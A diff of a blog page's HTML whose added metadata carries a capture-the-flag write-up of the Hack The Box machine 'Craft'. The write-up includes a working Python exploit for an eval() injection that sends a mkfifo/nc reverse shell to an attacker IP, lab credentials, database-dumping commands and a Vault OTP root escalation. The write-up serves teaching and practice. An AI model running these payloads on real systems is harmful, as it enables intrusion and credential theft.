@@ -1,24 +1,24 @@
 <!DOCTYPE html>
 <html lang="en" dir="auto" data-theme="dark">
 
-<head><script src="/livereload.js?mindelay=10&amp;v=2&amp;port=1313&amp;path=livereload" data-no-instant defer></script><meta charset="utf-8">
+<head><meta charset="utf-8">
 <meta http-equiv="X-UA-Compatible" content="IE=edge">
 <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
-<meta name="robots" content="noindex, nofollow">
+<meta name="robots" content="index, follow">
 <title>HTB - Craft | hallllow</title>
 <meta name="keywords" content="eval-injection, gogs, api, mysql, hashicorp-vault, ssh">
 <meta name="description" content="HTB Craft (Medium). A Gogs repo leaks dinesh&#39;s creds, the brewing API has an eval() injection in the abv parameter that lands a shell in a Docker container, the DB config leaks MySQL creds, the user table hands over gilfoyle, his repo holds an id_rsa for SSH (user.txt), and root falls by abusing a HashiCorp Vault SSH OTP role.">
 <meta name="author" content="hallllow">
-<link rel="canonical" href="http://localhost:1313/posts/craft/">
+<link rel="canonical" href="https://ctf-hallllow.blog/posts/craft/">
 <link crossorigin="anonymous" href="/assets/css/stylesheet.2f5ba2d76513f6b2c8f94c270d9bc4706ea61176cdb2dcab40029862dbd06d2a.css" integrity="sha256-L1ui12UT9rLI&#43;UwnDZvEcG6mEXbNstyrQAKYYtvQbSo=" rel="preload stylesheet" as="style">
-<link rel="icon" href="http://localhost:1313/favicon.ico">
-<link rel="icon" type="image/png" sizes="16x16" href="http://localhost:1313/favicon-16x16.png">
-<link rel="icon" type="image/png" sizes="32x32" href="http://localhost:1313/favicon-32x32.png">
-<link rel="apple-touch-icon" href="http://localhost:1313/apple-touch-icon.png">
-<link rel="mask-icon" href="http://localhost:1313/safari-pinned-tab.svg">
+<link rel="icon" href="https://ctf-hallllow.blog/favicon.ico">
+<link rel="icon" type="image/png" sizes="16x16" href="https://ctf-hallllow.blog/favicon-16x16.png">
+<link rel="icon" type="image/png" sizes="32x32" href="https://ctf-hallllow.blog/favicon-32x32.png">
+<link rel="apple-touch-icon" href="https://ctf-hallllow.blog/apple-touch-icon.png">
+<link rel="mask-icon" href="https://ctf-hallllow.blog/safari-pinned-tab.svg">
 <meta name="theme-color" content="#2e2e33">
 <meta name="msapplication-TileColor" content="#2e2e33">
-<link rel="alternate" hreflang="en" href="http://localhost:1313/posts/craft/">
+<link rel="alternate" hreflang="en" href="https://ctf-hallllow.blog/posts/craft/">
 <noscript>
     <style>
         #theme-toggle,
@@ -36,7 +36,82 @@
 </script><link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cinzel+Decorative:wght@700;900&family=Cinzel:wght@600;700&family=Inter:wght@400;500;600;700;800&family=Space+Grotesk:wght@500;600;700&family=Spectral:ital,wght@0,400;0,500;0,600;1,400&family=JetBrains+Mono:wght@400;500&display=swap">
+<meta property="og:url" content="https://ctf-hallllow.blog/posts/craft/">
+  <meta property="og:site_name" content="hallllow">
+  <meta property="og:title" content="HTB - Craft">
+  <meta property="og:description" content="HTB Craft (Medium). A Gogs repo leaks dinesh&#39;s creds, the brewing API has an eval() injection in the abv parameter that lands a shell in a Docker container, the DB config leaks MySQL creds, the user table hands over gilfoyle, his repo holds an id_rsa for SSH (user.txt), and root falls by abusing a HashiCorp Vault SSH OTP role.">
+  <meta property="og:locale" content="en_us">
+  <meta property="og:type" content="article">
+    <meta property="article:section" content="posts">
+    <meta property="article:published_time" content="2026-11-04T00:00:00+00:00">
+    <meta property="article:modified_time" content="2026-11-04T00:00:00+00:00">
+    <meta property="article:tag" content="Eval-Injection">
+    <meta property="article:tag" content="Gogs">
+    <meta property="article:tag" content="Api">
+    <meta property="article:tag" content="Mysql">
+    <meta property="article:tag" content="Hashicorp-Vault">
+    <meta property="article:tag" content="Ssh">
+      <meta property="og:image" content="https://ctf-hallllow.blog/posts/craft/featured.png">
 
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:image" content="https://ctf-hallllow.blog/posts/craft/featured.png">
+  <meta name="twitter:title" content="HTB - Craft">
+  <meta name="twitter:description" content="HTB Craft (Medium). A Gogs repo leaks dinesh&#39;s creds, the brewing API has an eval() injection in the abv parameter that lands a shell in a Docker container, the DB config leaks MySQL creds, the user table hands over gilfoyle, his repo holds an id_rsa for SSH (user.txt), and root falls by abusing a HashiCorp Vault SSH OTP role.">
+
+
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BreadcrumbList",
+  "itemListElement": [
+    {
+      "@type": "ListItem",
+      "position":  1 ,
+      "name": "Raids",
+      "item": "https://ctf-hallllow.blog/posts/"
+    }, 
+    {
+      "@type": "ListItem",
+      "position":  2 ,
+      "name": "HTB - Craft",
+      "item": "https://ctf-hallllow.blog/posts/craft/"
+    }
+  ]
+}
+</script>
+<script type="application/ld+json">
+{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "HTB - Craft",
+  "name": "HTB - Craft",
+  "description": "HTB Craft (Medium). A Gogs repo leaks dinesh's creds, the brewing API has an eval() injection in the abv parameter that lands a shell in a Docker container, the DB config leaks MySQL creds, the user table hands over gilfoyle, his repo holds an id_rsa for SSH (user.txt), and root falls by abusing a HashiCorp Vault SSH OTP role.",
+  "keywords": [
+    "eval-injection", "gogs", "api", "mysql", "hashicorp-vault", "ssh"
+  ],
+  "articleBody": " TL;DR - A brewery site points at a Gogs instance and a REST API. A public commit on Gogs leaks dinesh’s creds, and digging through the API code I find an eval() on the abv parameter of the /brew endpoint. I abuse it with a little python script for a reverse shell, landing inside a Docker container. The DB config there leaks MySQL creds, the user table hands me gilfoyle, and his repo has an id_rsa that logs me into the actual host over SSH (user.txt). For root, gilfoyle manages HashiCorp Vault, and there’s an SSH OTP role called root_otp, so I just ask Vault for a one-time password and SSH straight in as root.\nRecon As always, I started with a full nmap scan on the target.\nnmap -sV -sC -p- -oN nmap/craft 10.129.84.97 Three ports open. 443 is nginx 1.15.8, and then two SSH services, one on the default 22 and another on 6022, which is already a bit odd. Let’s start with the webpage on 443.\nPoking around the page and clicking the buttons on the right, one sends me to gogs.craft.htb and the other (the API one) to api.craft.htb, so I threw both on my /etc/hosts and went to look at each. Starting with the API.\nIt’s exactly what the name says, an API. Could be useful later, so I noted it and moved on to gogs.craft.htb.\nGogs is a self-hosted Git service, basically a lightweight GitHub you can spin up on your own server. So I went exploring and found some public repos.\nGogs leak → eval() injection in the API And there it is, credentials just sitting in a commit for the user dinesh:4aUh0A8PbVJxgd. I logged into Gogs as him and got straight in. Then, digging through the repo, I spotted something tasty, a possible command injection.\nLooking closer, you can send a POST request to /brew and abuse an eval() call. The vulnerable line is basically eval('%s \u003e 1' % request.json['abv']), so whatever I stuff into the abv field gets evaluated as Python. There was even an open issue spelling it out for me.\nSo with valid creds (login gives you a token) and an example /brew request to work from, I wrote a little python3 script to chain it together (yeah, I’m putting my scripting to the test).\nimport requests import urllib3 urllib3.disable_warnings() url = 'https://api.craft.htb/api/auth/login' r = requests.get(url, auth=('dinesh','4aUh0A8PbVJxgd'), verify=False) print(r.status_code) print(r.text) token = r.json().get(\"token\") url_brew = 'https://api.craft.htb/api/brew/' cmd = 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2\u003e\u00261|nc 10.10.16.100 4444 \u003e/tmp/f' craft_header = {'X-Craft-API-Token': token} data = {'name': 'bullshit', 'brewer': 'bullshit', 'style': 'bullshit', 'abv': f\"__import__('os').system('{cmd}')\" } r2 = requests.post(url_brew, headers=craft_header, json=data, verify=False) print(r2.status_code) print(r2.text) The script logs in as dinesh, grabs his token, then submits a POST to /brew with the code injection in the abv field. Fire it off with a listener ready and…\nShell. Nice.\nOut of the container → the database Except, apparently I landed inside a Docker container, so I need to find a way over to the actual machine. Poking around, I found the database config file.\nInside were MySQL creds, craft:qLGockJ6G2J75O. I tried talking to the database with the mysql client but no luck, so I fell back to python instead.\npython -c \"import pymysql; c=pymysql.connect(host='db',user='craft',password='qLGockJ6G2J75O',db='craft'); cur=c.cursor(); cur.execute('SHOW TABLES'); print(cur.fetchall())\" Two tables, user and brew. Let’s see what’s in the users one.\npython -c \"import pymysql; c=pymysql.connect(host='db',user='craft',password='qLGockJ6G2J75O',db='craft'); cur=c.cursor(); cur.execute('SELECT * FROM user'); print(cur.fetchall())\" Three users. One we already know, and two new ones, ebachman:llJ77D8QFkLPQB and gilfoyle:ZEU3N8WNM2rh4T. I tried SSH with them first but no luck, so I went back to the Gogs webapp and logged in as gilfoyle (ebachman’s login didn’t work). And this guy is interesting, he seems to manage the infra for the server, and sitting in his repo was an id_rsa (and the matching pub key).\ngilfoyle → SSH → user.txt So I pulled the id_rsa down to my machine and just SSH’d in with it. It asked for a passphrase, I threw gilfoyle’s password at it, and I was in.\nWhich also gave me the user flag.\n382e8f2c0ca8e5707de44c0abd722413 Privilege escalation (Vault SSH OTP) Time to go for root. Looking around the box, I noticed gilfoyle is managing HashiCorp Vault, he’s got a .vault-token lying around, and checking secrets.sh…\n…I can see there’s an SSH role called root_otp that was set up. Vault’s SSH secrets engine can hand out one-time passwords for SSH, so if I can ask Vault for a root_otp credential, I get a valid one-time password to log in as root. No cracking, no keys, just ask nicely. After a bit of reading on how to pull a credential for a specific role, this is the command.\nvault write ssh/creds/root_otp ip=127.0.0.1 Got it, root:a75d7e9a-d2ff-f028-456f-ab13138f720f. Now all I have to do is SSH to root and paste that OTP as the password.\nssh root@127.0.0.1 And we’re root. Box done.\n66485079dcc63b6cb4aafd7cf35ae123 Kill chain summary Phase Vector Result Recon 443 webapp → gogs + api vhosts attack surface Foothold creds leaked in a Gogs commit dinesh on Gogs + API Shell eval() injection on the /brew abv param reverse shell (Docker container) Lateral DB config → MySQL user table gilfoyle creds + his id_rsa User SSH with gilfoyle’s key shell on the host (user.txt) Root HashiCorp Vault SSH OTP role root_otp root via one-time password (root.txt) Final thoughts Really nice box, the kind where every step is a logical breadcrumb into the next one. The eval() on the abv field is a lovely reminder of why you never feed user input into eval, and the Vault SSH OTP finish was something new for me, way cleaner than the usual kernel exploit or sudo misconfig. Also a good excuse to write some python instead of copy-pasting a PoC, which I’m always here for. Solid Medium, enjoyed this one.\n",
+  "wordCount" : "963",
+  "inLanguage": "en",
+  "image": "https://ctf-hallllow.blog/posts/craft/featured.png","datePublished": "2026-11-04T00:00:00Z",
+  "dateModified": "2026-11-04T00:00:00Z",
+  "author":{
+    "@type": "Person",
+    "name": "hallllow"
+  },
+  "mainEntityOfPage": {
+    "@type": "WebPage",
+    "@id": "https://ctf-hallllow.blog/posts/craft/"
+  },
+  "publisher": {
+    "@type": "Organization",
+    "name": "hallllow",
+    "logo": {
+      "@type": "ImageObject",
+      "url": "https://ctf-hallllow.blog/favicon.ico"
+    }
+  }
+}
+</script>
 </head>
 <body class="hw-on" id="top">
     <div class="hw-wall" aria-hidden="true"></div>
@@ -253,19 +328,19 @@
 
   <footer class="post-footer">
     <ul class="post-tags">
-      <li><a href="http://localhost:1313/tags/eval-injection/">Eval-Injection</a></li>
-      <li><a href="http://localhost:1313/tags/gogs/">Gogs</a></li>
-      <li><a href="http://localhost:1313/tags/api/">Api</a></li>
-      <li><a href="http://localhost:1313/tags/mysql/">Mysql</a></li>
-      <li><a href="http://localhost:1313/tags/hashicorp-vault/">Hashicorp-Vault</a></li>
-      <li><a href="http://localhost:1313/tags/ssh/">Ssh</a></li>
+      <li><a href="https://ctf-hallllow.blog/tags/eval-injection/">Eval-Injection</a></li>
+      <li><a href="https://ctf-hallllow.blog/tags/gogs/">Gogs</a></li>
+      <li><a href="https://ctf-hallllow.blog/tags/api/">Api</a></li>
+      <li><a href="https://ctf-hallllow.blog/tags/mysql/">Mysql</a></li>
+      <li><a href="https://ctf-hallllow.blog/tags/hashicorp-vault/">Hashicorp-Vault</a></li>
+      <li><a href="https://ctf-hallllow.blog/tags/ssh/">Ssh</a></li>
     </ul>
 <nav class="paginav">
-  <a class="prev" href="http://localhost:1313/posts/redelegate/">
+  <a class="prev" href="https://ctf-hallllow.blog/posts/redelegate/">
     <span class="title">« Prev</span>
     <span>HTB - Redelegate</span>
   </a>
-  <a class="next" href="http://localhost:1313/posts/voleur/">
+  <a class="next" href="https://ctf-hallllow.blog/posts/voleur/">
     <span class="title">Next »</span>
     <span>HTB - Voleur</span>
   </a>
@@ -280,33 +355,34 @@
     <section class="rail-sec">
       <h2 class="rail-h">most_read</h2>
       <ul class="rail-reads">
+          <li><a href="/posts/pirate/">Pirate</a></li>
+          <li><a href="/posts/blackfield/">Blackfield</a></li>
+          <li><a href="/posts/jerry/">Jerry</a></li>
           <li><a href="/posts/vulncicada/">VulnCicada</a></li>
-          <li><a href="/posts/reddish/">Reddish</a></li>
-          <li><a href="/posts/manager/">Manager</a></li>
-          <li><a href="/posts/driver/">Driver</a></li>
       </ul>
     </section>
     <section class="rail-sec">
       <h2 class="rail-h">#tags</h2>
       <div class="rail-tags">
           <a href="/tags/active-directory/">Active-Directory</a>
+          <a href="/tags/acl-abuse/">Acl-Abuse</a>
           <a href="/tags/adcs/">Adcs</a>
           <a href="/tags/dcsync/">Dcsync</a>
-          <a href="/tags/acl-abuse/">Acl-Abuse</a>
           <a href="/tags/kerberoasting/">Kerberoasting</a>
-          <a href="/tags/bloodhound/">Bloodhound</a>
-          <a href="/tags/file-upload/">File-Upload</a>
           <a href="/tags/gmsa/">Gmsa</a>
+          <a href="/tags/asrep-roasting/">Asrep-Roasting</a>
+          <a href="/tags/bloodhound/">Bloodhound</a>
+          <a href="/tags/constrained-delegation/">Constrained-Delegation</a>
+          <a href="/tags/file-upload/">File-Upload</a>
           <a href="/tags/golden-ticket/">Golden-Ticket</a>
           <a href="/tags/mssql/">Mssql</a>
-          <a href="/tags/nfs/">Nfs</a>
-          <a href="/tags/password-spraying/">Password-Spraying</a>
       </div>
     </section>
 
     <section class="rail-sec">
       <h2 class="rail-h">timeline</h2>
       <ul class="rail-time">
+          <li><span class="mo">12/2026</span><span class="ct">3 posts</span></li>
           <li><span class="mo">11/2026</span><span class="ct">8 posts</span></li>
           <li><span class="mo">10/2026</span><span class="ct">12 posts</span></li>
           <li><span class="mo">09/2026</span><span class="ct">1 post</span></li>
@@ -321,7 +397,7 @@
 
     
 <footer class="footer">
-        <span>&copy; 2026 <a href="http://localhost:1313/">hallllow</a></span> · 
+        <span>&copy; 2026 <a href="https://ctf-hallllow.blog/">hallllow</a></span> · 
 
     
     
